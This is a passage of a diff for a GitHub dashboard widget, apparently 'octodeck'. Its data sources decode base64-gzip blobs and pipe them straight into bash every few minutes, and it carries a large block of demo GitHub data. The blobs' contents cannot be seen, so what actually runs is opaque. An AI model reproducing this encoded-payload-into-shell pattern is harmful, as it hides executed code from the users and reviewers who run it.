EuT04jPBdg5qc0TdP1h22uWvXt0NGvr4sdmfQb0gGJoRm1nNCn7CtSQpC65w6gMnA7Tekpl3rUyqtDPvMrN6Z6+zdnlNEm7HenBFtp10f4kxMY7891rHebaJ77R6f24bteW+vu2kf6oMgZ86ugD4e7mXQnZ6CXkFW3M3VUBOd2JS9wm+Pz3Xgc2XL4dsRGX3Ut8R0w6Fk1z7m9I7xw6xeCMqdrilW9fGEJohMx/egzuTmA0bj4r+gqfkCYk/kt+jT5dlWuf/1xTRjUUmxqDzXejVhtVVXqaJjx4Mmw35qBrp+US3eo5RPtyF12ClV8rstaHGCJXp4ZaU+HkD9RzW3ZZ/lisqW0sWCjdGO4nsV3lVtm3VZtddzIYuoKohfOaawsHa+iC2Lj5g720wa5tK3sinPZkwZtPEF9L6qdVQL1/nH/aOfwtFE7dXDxzm6ruX4key15kRCk29nc468QeIU/xcnErFvZir65ehk9CKwK77x5a6KxiM6ejDPHBPufvVpGcBHsbDW09YCQRJl9GVMx2qkkgrTntfS1HbhN2T1W8sEM0u+IOQADS29uJkKZvm+fmqqpubPPCOs6bzpuoSiexapCetVuE9mD3taLgs44YCnbWut+bhLR18T+CjMy0oJjJ77XF+RFp94QXrY8Kf02Wwy+uP8kdd3PDwJEkZaiWeOyvWFiv6zM09NLtr/bttImg+4moIe+RzRSeCw/5XXPpfX5M6S3vsCbJ+ba3JoSdtfh91ZSynnVnL05u16bUfWH5KhJdI6p87ggEmbcwOGlGg9fbQP4JAu75BCzI3+XcMw22/hbmN7Znhqx839b0ZWnTAnln0R5qbWyWW/u3OSaVwjbrxSWZVfLW71GcizeugkUJujY0zHBLfwMzVxCde47mwVdBNPukc+y/DVwyx4UttvYtD+aOAOZMxxtXtAHfIHOZqu/WGu3l2UTgve+90vdYZ9UDSOIdUh+Zqr/yJT77rl7SHcgsAuGRA+a0AwXwDbS+usKs2NNd251jeu+ihglgLXjbbJcQb7Y++8fN1cx1LBKAfr5zMHvzGJ8gN9RtzHVr/fPxixuTmQOPYDFnQAM87BRM1t/n/2YvjXX+kuZe+fSOcb05YkAAA=""" + "\nOCTO_DASH") every 5m json timeout 40s
+  source watchData = cmd("export OCTO_WATCH=${sh(toJson(watch))}; echo 'H4sIAAAAAAACA51Wf2/bNhD9X5/iyjmVnUay0wHDZsMpsqBbCwxNkQboMMcIFIm2OcuSQ1LJUsfffe9Iy3actOkGIwjJe7zffCcjLUVV8Pn4/ORdv7E4PTk/vXSbbrQMivL20pp+o5klVtKrPdMK5Gxu7y7LabNFC5prVdgRhQtRTkXX6koeCGtEd88cCC3nJZaD4YGQWpfarZcXRUii4fWKHi0DNaIBRV9w6KwKGtL9PY7W+z6JosrzJwWDIY57ZCeyoNqxHsl/lKVOj0aKtb+gtJzNkiKj6IbGEzpqZ/KmzSrp9dHLQ387oJ1YRklunglGjJWdVFdRmitqjictUoaK0pIqjE3yXGaiRovu89jdzPgggjoGOJ5UdkKA28r8tyD44ndFtOXvBzhn1LiQGXwkW9Lvyr6rrr7hplOIVqld2DPhplb39Pc1RZrCeDB8g52xQI2BeL0VCcrLLdQKrvviupL6jhYiUP1OUObZpRpB+fvfPgX464dBGIxKTZqdazjLPcpKJCBNjIRZLSDBlmh/8OI4+iuJvnSiXy7jdjTcv99v43ff5sX9vohjgdUjVAttU1hVVJJ6PWiSJknxr7wtpMY70Xt77f1lj4pkJnn7w357CTFauYB5h+KOffmyPmLgqodrxcAj0sY16YbqkotC2VLfNd31Ll2sFF2IA2fHnfDiQvDj49VntNUpYyiTJtVqblVZUKVzbhQ9Tr5IfVJWhSVka+pXynzU6obfszLHOp2oG9T4Rslbqd8l5hOu6fXBp+pqo3VemYnMji032SzRd38kxbhKxnLlCsLKUZIlPBklVW5/1UmRTs7kqJazQyCbBcVxTNB3gmepeO97+mQi0+lZmefVfHUmocz/lDGVNE13aLp0+vHtB86ALfF4fFRLuJfnZxJ9Y+wzyJxl9kzmkpsFwmT8gR10Xs6rq1ytAuU8wrxAoRQ6u6leHbZarsqioQRFiP3wta/ylZbJNMjKQroGbaxaNvAFhgrHc/6avKbOt2nLzuawN5taSCnKtl9Jizto8T/YCtHnmSOdFL4iuQmx+lKjlGiPPEPHbhHA98CfJgNmdauTOYV6hjc/AgLxiJDe/vn+PGAimysaAzC5zikakXvqnCZBRx7bHl/n8d+mLAQi3zqCbyLQab/xpk6nTpHPQnI+uQovHM1I0AwGVkIv+sQpCx9p/Rp9wgDyXlOVz92gM4xn0hju9Hbb1yt8ws9NhTwP8Ehjh71nXvNEJhhDKf3Y6eyERcx9FF4UFzqkkCj8qhbhmRh84XqdRoni+QE4+11QFOGdkazvuS37SNZsaoXGKaertoGg27DmwDMQdw35yLuDhqw33YZchpyhNd+zta/oBg4kQFCXTrqICw2jyxl/QyhT/vxT5xA0bdMJWgXI5oDqTA/frDM9bFFiiEMwwPDcb/qaogSLZYvTVV7KAmNE4h5PFDzn1Dbjqbxz8yXR1tyCHZtCixbj45skB5lvkHV7QOgmBeFZcQq6MPWQW2FTiNaB41iWbnNtLQNXsIgpY3W0UkrOGcPCHU4GroObTM1OvOFoL1krmHvCZsyGvYFx9YOGZEXjHrAm9Q1irSkHZzNqh8JdvOtQGHTCZP4U0rP8bohXjux9bh6y/wPVa3yKgdd8AuxnRPxoIsR+Hng1qGFiUqUuM4xHHvhbiv2k8IngVbzF/Kt8z30xtufFY9RaofZjAjdAOfHD0dH3DeSJ3K1kzhMFA4UtPADH9ZSps+wn+i6qztYzl1fd9hC01XuU2Mfy7dHmcUuSRbbTqdr30aMvgq1+M9XVBvLgG6E2778Vzo2r8vrDYV0+xwwtWjrDQ/fSHfm4p74gUJP7EnTURFvctIKtCcoTRE1RrkRND4GeXBZjCyuoUof4+7/p0FuSIwhc7ZwARO/rJ4RLC9x7xPPBv+q0YBkvDQAA' | base64 -d | gzip -d | bash") every 3m json timeout 40s
+  source repoData = cmd("export OCTO_REPO=${sh(selRepo)}; echo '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' | base64 -d | gzip -d | bash") every 2m json timeout 40s
+  source repoSearch = http(searchQ == "" ? null : "https://api.github.com/search/repositories?q=${enc(searchQ)}&sort=stars&order=desc&per_page=12", {Accept: "application/vnd.github+json"}) every 5m json timeout 20s status
+  source detailData = cmd("export OCTO_KIND=${sh(detailKind)} OCTO_REPO=${sh(detailRepo)} OCTO_NUM=${sh(detailNum)}; echo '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' | base64 -d | gzip -d | bash -s --") every 2m json timeout 40s
+
+  // ---------- demo fixture (only used by screens.txt previews) ----------
+  let DEMO_NOW = 1798536000
+  let demoWeeks = range(53).map(w => range(7).map(d => { d: "", c: (w * 13 + d * 7 + w * d) % 5 }))
+  let demoDash = {
+    ok: true, auth: true, login: "Djoystick", name: "Dmitry", bio: "Building small tools for a big desktop.",
+    avatar: "", url: "https://github.com/Djoystick", status: { emoji: "🛠️", message: "Shipping octodeck" },
+    followers: 128, following: 42, reposCount: 16, updated: "2026-12-29T07:40:00Z", ts: DEMO_NOW, stale: false,
+    errors: [], rateLimit: { limit: 5000, remaining: 4872, reset: DEMO_NOW + 1800 },
+    reviewsCount: 2, prsCount: 2, issuesCount: 2,
+    reviews: [
+      { repo: "octodeck/lab", number: 14, title: "Add heatmap month labels", url: "https://github.com/octodeck/lab/pull/14", author: "djoystick", avatar: "", updated: "2026-12-29T07:25:00Z", ts: DEMO_NOW - 900, draft: false, decision: "REVIEW_REQUIRED", mergeable: "MERGEABLE", additions: 148, deletions: 22, files: 6 },
+      { repo: "cli/cli", number: 1310, title: "Improve auth token refresh hints", url: "https://github.com/cli/cli/pull/1310", author: "ghost", avatar: "", updated: "2026-12-29T05:30:00Z", ts: DEMO_NOW - 7200, draft: false, decision: "REVIEW_REQUIRED", mergeable: "MERGEABLE", additions: 64, deletions: 11, files: 3 }
+    ],
+    prs: [
+      { repo: "Djoystick/openrouter-free-agents", number: 22, title: "Add monthly release cadence", url: "https://github.com/Djoystick/openrouter-free-agents/pull/22", author: "Djoystick", avatar: "", updated: "2026-12-28T19:10:00Z", ts: DEMO_NOW - 43200, draft: false, decision: "", mergeable: "MERGEABLE", additions: 210, deletions: 30, files: 5 },
+      { repo: "octodeck/lab", number: 11, title: "Persist the last tab across launches", url: "https://github.com/octodeck/lab/pull/11", author: "Djoystick", avatar: "", updated: "2026-12-27T14:00:00Z", ts: DEMO_NOW - 129600, draft: false, decision: "APPROVED", mergeable: "MERGEABLE", additions: 42, deletions: 8, files: 2 }
+    ],
+    issues: [
+      { repo: "octodeck/lab", number: 12, title: "Pin repositories from the deck", url: "https://github.com/octodeck/lab/issues/12", author: "djoystick", updated: "2026-12-28T22:00:00Z", ts: DEMO_NOW - 36000, labels: [{ name: "enhancement", color: "a2eeef" }, { name: "good first issue", color: "7057ff" }], comments: 3 },
+      { repo: "cli/cli", number: 1302, title: "Document notifications scope for fine-grained tokens", url: "https://github.com/cli/cli/issues/1302", author: "ghost", updated: "2026-12-27T10:00:00Z", ts: DEMO_NOW - 79200, labels: [{ name: "docs", color: "0075ca" }], comments: 5 }
+    ],
+    notifications: [
+      { id: "16123456789", title: "Add heatmap month labels", type: "PullRequest", reason: "review_requested", repo: "octodeck/lab", unread: true, updated: "2026-12-29T07:25:00Z", ts: DEMO_NOW - 900, web: "https://github.com/octodeck/lab/pull/14", number: 14 },
+      { id: "16123456790", title: "Pin repositories from the deck", type: "Issue", reason: "mention", repo: "octodeck/lab", unread: true, updated: "2026-12-29T06:10:00Z", ts: DEMO_NOW - 5400, web: "https://github.com/octodeck/lab/issues/12", number: 12 },
+      { id: "16123456791", title: "Add monthly release cadence", type: "PullRequest", reason: "author", repo: "Djoystick/openrouter-free-agents", unread: true, updated: "2026-12-28T19:10:00Z", ts: DEMO_NOW - 86400, web: "https://github.com/Djoystick/openrouter-free-agents/pull/22", number: 22 },
+      { id: "16123456792", title: "Improve auth token refresh hints", type: "PullRequest", reason: "comment", repo: "cli/cli", unread: true, updated: "2026-12-27T20:00:00Z", ts: DEMO_NOW - 172800, web: "https://github.com/cli/cli/pull/1310", number: 1310 }
+    ],
+    contributions: { total: 1362, currentStreak: 3, longestStreak: 19, activeDays: 116, weeks: demoWeeks },
+    languages: [{ name: "TypeScript", color: "#3178c6", count: 7 }, { name: "JavaScript", color: "#f1e05a", count: 4 }, { name: "Python", color: "#3572A5", count: 3 }, { name: "Kotlin", color: "#A97BFF", count: 1 }],
+    topRepos: [{ repo: "Djoystick/openrouter-free-agents", desc: "Pick free OpenRouter models for agents", stars: 14, lang: "Python", url: "https://github.com/Djoystick/openrouter-free-agents" }, { repo: "Djoystick/omarchy-dotfiles", desc: "Personal Omarchy tweaks", stars: 9, lang: "Shell", url: "https://github.com/Djoystick/omarchy-dotfiles" }, { repo: "Djoystick/octodeck", desc: "GitHub command deck for the launcher", stars: 7, lang: "TypeScript", url: "https://github.com/Djoystick/octodeck" }]
+  }
+  let demoWatch = {
+    ok: true, ts: DEMO_NOW, errors: [], error: "",
+    repos: [
+      { repo: "cli/cli", desc: "GitHub's official command line tool", url: "https://github.com/cli/cli", stars: 42100, forks: 7600, private: false, archived: false, lang: "Go", langColor: "#00ADD8", branch: "trunk", ci: "success", issues: 1114, prs: 78, release: { tag: "v2.83.0", name: "v2.83.0", url: "https://github.com/cli/cli/releases/tag/v2.83.0", at: "2026-12-20T18:00:00Z" }, starred: true, sub: "SUBSCRIBED", pushedTs: DEMO_NOW - 9600 },
+      { repo: "octodeck/lab", desc: "GitHub command deck for the launcher", url: "https://github.com/octodeck/lab", stars: 7, forks: 1, private: true, archived: false, lang: "TypeScript", langColor: "#3178c6", branch: "main", ci: "success", issues: 3, prs: 2, release: { tag: "v0.1.0", name: "octodeck 0.1.0", url: "https://github.com/octodeck/lab/releases/tag/v0.1.0", at: "2026-12-18T12:00:00Z" }, starred: true, sub: "SUBSCRIBED", pushedTs: DEMO_NOW - 7200 },
+      { repo: "Djoystick/openrouter-free-agents", desc: "Pick free OpenRouter models for agents", url: "https://github.com/Djoystick/openrouter-free-agents", stars: 14, forks: 2, private: false, archived: false, lang: "Python", langColor: "#3572A5", branch: "main", ci: "failure", issues: 2, prs: 0, release: null, starred: true, sub: "UNSUBSCRIBED", pushedTs: DEMO_NOW - 148800 }
+    ]
+  }
+  let demoRepo = {
+    ok: true, ts: DEMO_NOW, repo: "octodeck/lab", error: "",
+    info: { name: "octodeck/lab", desc: "GitHub command deck for the launcher", url: "https://github.com/octodeck/lab", stars: 7, forks: 1, private: true, archived: false, lang: "TypeScript", langColor: "#3178c6", branch: "main", ci: "success", starred: true, sub: "SUBSCRIBED" },
+    issues: [
+      { number: 12, title: "Pin repositories from the deck", url: "https://github.com/octodeck/lab/issues/12", updated: "2026-12-28T22:00:00Z", ts: DEMO_NOW - 36000, author: "djoystick", avatar: "", labels: [{ name: "enhancement", color: "a2eeef" }, { name: "good first issue", color: "7057ff" }], comments: 3 },
+      { number: 9, title: "Month labels above the contribution heatmap", url: "https://github.com/octodeck/lab/issues/9", updated: "2026-12-27T09:00:00Z", ts: DEMO_NOW - 90000, author: "djoystick", avatar: "", labels: [{ name: "design", color: "fbca04" }], comments: 1 },
+      { number: 7, title: "Cache watchlist snapshots for offline launches", url: "https://github.com/octodeck/lab/issues/7", updated: "2026-12-24T16:00:00Z", ts: DEMO_NOW - 324000, author: "ghost", avatar: "", labels: [{ name: "enhancement", color: "a2eeef" }], comments: 4 }
+    ],
+    prs: [
+      { number: 14, title: "Add heatmap month labels", url: "https://github.com/octodeck/lab/pull/14", updated: "2026-12-29T07:25:00Z", ts: DEMO_NOW - 900, draft: false, mergeable: "MERGEABLE", decision: "REVIEW_REQUIRED", additions: 148, deletions: 22, files: 6, author: "djoystick", head: "heatmap-labels", base: "main" },
+      { number: 11, title: "Persist the last tab across launches", url: "https://github.com/octodeck/lab/pull/11", updated: "2026-12-27T14:00:00Z", ts: DEMO_NOW - 129600, draft: true, mergeable: "UNKNOWN", decision: "", additions: 42, deletions: 8, files: 2, author: "djoystick", head: "persist-tab", base: "main" }
+    ],
+    releases: [
+      { tag: "v0.1.0", name: "octodeck 0.1.0", url: "https://github.com/octodeck/lab/releases/tag/v0.1.0", at: "2026-12-18T12:00:00Z", ts: DEMO_NOW - 920000, pre: false }
+    ],
+    runs: [
+      { id: 9001, workflow: "CI", title: "Add heatmap month labels", status: "completed", conclusion: "success", branch: "heatmap-labels", url: "https://github.com/octodeck/lab/actions/runs/9001", at: "2026-12-29T07:20:00Z", ts: DEMO_NOW - 1200 },
+      { id: 8994, workflow: "CI", title: "Persist the last tab across launches", status: "completed", conclusion: "failure", branch: "persist-tab", url: "https://github.com/octodeck/lab/actions/runs/8994", at: "2026-12-27T13:50:00Z", ts: DEMO_NOW - 138000 },
+      { id: 8988, workflow: "Release", title: "v0.1.0", status: "completed", conclusion: "success", branch: "main", url: "https://github.com/octodeck/lab/actions/runs/8988", at: "2026-12-18T12:00:00Z", ts: DEMO_NOW - 920000 }
+    ],
+    counts: { issues: 3, prs: 2 }
+  }
+
+  let demoDetail = {
+    ok: true, ts: DEMO_NOW, repo: "octodeck/lab", kind: "pr", number: 14, error: "",
+    item: {
+      title: "Add heatmap month labels", state: "open", draft: false, merged: false,
+      body: "Adds month labels above the contribution heatmap and keeps the grid readable on narrow tiles. Closes #9.",
+      author: "djoystick", avatar: "", url: "https://github.com/octodeck/lab/pull/14",
+      updated: "2026-12-29T07:25:00Z", additions: 148, deletions: 22, files: 6,
+      head: "heatmap-labels", base: "main", comments: 2,
+      labels: [{ name: "enhancement", color: "a2eeef" }, { name: "ui", color: "fbca04" }]
+    },
+    comments: [
+      { author: "djoystick", body: "Ready for another pass — labels now follow the theme palette.", at: "2026-12-29T07:10:00Z", ts: DEMO_NOW - 1800 },
+      { author: "octocat", body: "Looks clean. One nit: keep the month text at 6px on AMBER.", at: "2026-12-29T07:22:00Z", ts: DEMO_NOW - 600 }
+    ],
+    files: [
+      { path: "src/ui/Heatmap.tsx", status: "modified", additions: 92, deletions: 14, changes: 106,
+        patch: "@@ -18,6 +18,9 @@\n-  const labelSize = 7;\n+  const labelSize = 6;\n+  const months = monthLabels(weeks);\n   return <Grid weeks={weeks} />;" },
+      { path: "src/ui/MonthLabels.tsx", status: "added", additions: 18, deletions: 0, changes: 18,
+        patch: "@@ -0,0 +1,3 @@\n+export function MonthLabels() {\n+  return null;\n+}" },
+      { path: "src/ui/Heatmap.module.css", status: "modified", additions: 24, deletions: 6, changes: 30,
+        patch: "@@ -4,3 +4,5 @@\n .heatmap { gap: 2px; }\n+.month-label { font-size: 6px; }\n-.month-label { font-size: 9px; }" },
+      { path: "tests/heatmap.test.ts", status: "modified", additions: 14, deletions: 2, changes: 16,
+        patch: "@@ -42,2 +42,3 @@\n+  expect(labels).toHaveLength(12);\n-  expect(labels).toHaveLength(11);" },
+      { path: "docs/preview.png", status: "added", additions: 0, deletions: 0, changes: 0, patch: "" }
+    ],
+    commits: [
+      { sha: "9f3a2c1", message: "Add month labels above the heatmap grid", author: "djoystick", at: "2026-12-29T06:00:00Z", ts: DEMO_NOW - 3600, url: "https://github.com/octodeck/lab/commit/9f3a2c1" },
+      { sha: "4be7210", message: "Tune spacing for narrow tiles", author: "djoystick", at: "2026-12-29T05:20:00Z", ts: DEMO_NOW - 6000, url: "https://github.com/octodeck/lab/commit/4be7210" },
+      { sha: "c81d05e", message: "Keep month text at 6px on AMBER", author: "octocat", at: "2026-12-29T06:56:00Z", ts: DEMO_NOW - 1200, url: "https://github.com/octodeck/lab/commit/c81d05e" }
+    ],
+    checks: [
+      { name: "lint", status: "completed", conclusion: "success", app: "github-actions", url: "https://github.com/octodeck/lab/actions/runs/1", ts: DEMO_NOW - 1500 },
+      { name: "test (unit)", status: "completed", conclusion: "failure", app: "github-actions", url: "https://github.com/octodeck/lab/actions/runs/2", ts: DEMO_NOW - 1400 },
+      { name: "build (linux)", status: "completed", conclusion: "success", app: "github-actions", url: "https://github.com/octodeck/lab/actions/runs/3", ts: DEMO_NOW - 1300 },
+      { name: "preview", status: "in_progress", conclusion: "", app: "vercel", url: "https://github.com/octodeck/lab/actions/runs/4", ts: DEMO_NOW - 500 }
+    ],
+    threads: [
+      { id: "PRRT_demo_thread_1", resolved: false, outdated: false, path: "src/ui/Heatmap.tsx", line: 42,
+        comments: [
+          { author: "octocat", body: "Keep the month label at 6px on AMBER; wider glyphs collide in the narrow tile.", at: "2026-12-29T07:05:00Z", ts: DEMO_NOW - 2400, url: "https://github.com/octodeck/lab/pull/14#discussion_r1" },
+          { author: "djoystick", body: "Fixed in c81d05e — spacing now follows the palette.", at: "2026-12-29T07:14:00Z", ts: DEMO_NOW - 1800, url: "https://github.com/octodeck/lab/pull/14#discussion_r2" }
+        ] },
+      { id: "PRRT_demo_thread_2", resolved: true, outdated: false, path: "src/ui/MonthLabels.tsx", line: 8,
+        comments: [
+          { author: "octocat", body: "Nice cleanup of the month calculation.", at: "2026-12-29T06:50:00Z", ts: DEMO_NOW - 3000, url: "https://github.com/octodeck/lab/pull/14#discussion_r3" }
+        ] }
+    ]
+  }
+  let demoIssue = {
+    ok: true, ts: DEMO_NOW, repo: "octodeck/lab", kind: "issue", number: 12, error: "",
+    item: {
+      title: "Pin repositories from the deck", state: "open", draft: false, merged: false,
+      body: "Let pinned repositories be managed straight from the deck, with a filter and a cap of twelve entries.",
+      author: "djoystick", avatar: "", url: "https://github.com/octodeck/lab/issues/12",
+      updated: "2026-12-28T22:00:00Z", additions: 0, deletions: 0, files: 0,
+      head: "", base: "", comments: 2,
+      labels: [{ name: "enhancement", color: "a2eeef" }, { name: "good first issue", color: "7057ff" }]
+    },
+    comments: [
+      { author: "octocat", body: "A compact filter plus a 12-repo cap sounds right for the 6×3 tile.", at: "2026-12-28T20:15:00Z", ts: DEMO_NOW - 40000 },
+      { author: "djoystick", body: "I'll keep the pinned list sorted by recent activity.", at: "2026-12-28T21:30:00Z", ts: DEMO_NOW - 39000 }
+    ],
+    files: [], commits: [], checks: [], threads: []
+  }
+
+  // ---------- HUD palette ----------
+  let hudAmber = hudTheme == 2
+  let hudPaper = hudTheme == 1
